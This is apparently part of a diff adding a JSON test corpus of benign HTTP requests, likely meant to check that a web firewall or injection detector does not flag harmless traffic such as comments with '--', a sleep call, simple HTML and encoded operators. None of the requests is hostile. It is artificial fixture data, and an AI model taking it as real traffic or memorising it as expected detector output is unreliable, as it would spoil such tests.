+    {"method": "POST", "uri": "/api/v1/posts", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"title\":\"JavaScript: the good parts\",\"body\":\"Learn JavaScript: a guide (part 2)\"}"},
+    {"method": "POST", "uri": "/api/v1/snippets", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"lang\":\"python\",\"code\":\"import time\\ntime.sleep(5)\\nprint(1)\"}"},
+    {"uri": "/track?event=click&target=%23buy-button", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/calc?expr=(1%2B2)*3", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/api/v1/items?filter=price%3E10+and+price%3C20", "headers": {"User-Agent": "python-requests/2.32.3"}},
+    {"uri": "/api/v1/items?filter=name%20eq%20%27Widget%27", "headers": {"User-Agent": "python-requests/2.32.3"}},
+    {"method": "POST", "uri": "/login", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/x-www-form-urlencoded"}, "body": "username=alice&password=correct+horse+battery"},
+    {"method": "POST", "uri": "/comment", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/x-www-form-urlencoded"}, "body": "comment=It%27s+5+o%27clock+--+time+for+tea"},
+    {"method": "POST", "uri": "/api/v1/comments", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"text\":\"I don't think so, but it's fine.\",\"rating\":5}"},
+    {"method": "POST", "uri": "/api/v1/comments", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"text\":\"The dogs' toys -- all of them -- are here\"}"},
+    {"method": "POST", "uri": "/api/v1/posts", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"html\":\"<p>Hello <b>world</b></p>\"}"},
+    {"method": "POST", "uri": "/graphql", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"query\":\"{ user(id: 1) { name email } }\",\"variables\":{\"id\":\"1\"}}"},
+    {"method": "PUT", "uri": "/api/v1/profile", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"bio\":\"Select your favourite from the list\"}"},
+    {"method": "DELETE", "uri": "/api/v1/sessions/current", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"method": "OPTIONS", "uri": "/api/v1/users", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Origin": "https://app.example.com"}},
+    {"method": "HEAD", "uri": "/health", "headers": {"User-Agent": "kube-probe/1.31"}},
+    {"uri": "/robots.txt", "headers": {"User-Agent": "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"}},
+    {"uri": "/sitemap.xml", "headers": {"User-Agent": "Mozilla/5.0 (compatible; bingbot/2.0)"}},
+    {"uri": "/download?file=report-2026.pdf", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/redirect?to=https%3A%2F%2Fexample.com%2Fpath%3Fa%3D1", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/feed.xml", "headers": {"User-Agent": "Feedly/1.0", "Referer": "https://feedly.com/"}},
+    {"uri": "/calendar?from=2026-01-01&to=2026-12-31", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/math?expr=1%2B1%3D2", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/video/stream.m3u8", "headers": {"User-Agent": "AppleCoreMedia/1.0.0"}},
+    {"uri": "/api/v1/me", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Authorization": "Bearer eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.c2ln", "X-Forwarded-For": "203.0.113.9, 10.0.0.1", "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8", "Accept-Language": "en-US,en;q=0.9"}}
+  ]
+}
